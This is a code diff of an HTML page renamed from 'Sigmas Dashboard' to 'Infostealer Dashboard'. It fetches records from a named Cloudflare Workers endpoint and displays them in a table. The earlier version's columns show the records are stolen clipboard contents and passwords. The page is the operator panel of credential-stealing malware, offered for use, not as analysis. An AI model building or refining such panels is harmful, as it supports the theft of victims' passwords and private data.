@@ -1,24 +1,76 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-    <title>Sigmas Dashboard</title>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Infostealer Dashboard</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      margin: 40px;
+      background-color: #f4f4f4;
+    }
+    h1 {
+      color: #333;
+    }
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      margin-top: 20px;
+    }
+    th, td {
+      padding: 12px;
+      border: 1px solid #ccc;
+      text-align: left;
+    }
+    th {
+      background-color: #007bff;
+      color: white;
+    }
+    tr:nth-child(even) {
+      background-color: #f9f9f9;
+    }
+  </style>
 </head>
 <body>
-    <h1>Sigmas Dashboard</h1>
-    <div id="data"></div>
+  <h1>Infostealer Dashboard</h1>
+  <button onclick="fetchData()">Refresh Data</button>
+  <div id="data-table"></div>
 
-    <script>
-        // Receive and display data
-        fetch('https://brianswissler.github.io/website-1/')
-            .then(response => response.json())
-            .then(data => {
-                let output = "<table><tr><th>Timestamp</th><th>Clipboard</th><th>Passwords</th></tr>";
-                data.forEach(item => {
-                    output += `<tr><td>${item.timestamp}</td><td>${item.clipboard}</td><td>${item.passwords}</td></tr>`;
-                });
-                output += "</table>";
-                document.getElementById('data').innerHTML = output;
+  <script>
+    function fetchData() {
+      fetch("https://sigmasdashboard.brianswissler.workers.dev/data")
+        .then(response => response.json())
+        .then(data => {
+          let table = document.getElementById("data-table");
+          table.innerHTML = "";
+
+          let headerRow = document.createElement("tr");
+          Object.keys(data[0]).forEach(key => {
+            let th = document.createElement("th");
+            th.textContent = key;
+            headerRow.appendChild(th);
+          });
+          table.appendChild(headerRow);
+
+          data.forEach(item => {
+            let row = document.createElement("tr");
+            Object.values(item).forEach(val => {
+              let td = document.createElement("td");
+              td.textContent = val;
+              row.appendChild(td);
             });
-    </script>
+            table.appendChild(row);
+          });
+        })
+        .catch(error => {
+          console.error("Error fetching data:", error);
+          document.getElementById("data-table").innerHTML = "<p>Failed to load data.</p>";
+        });
+    }
+
+    // Initial load
+    fetchData();
+  </script>
 </body>
 </html>
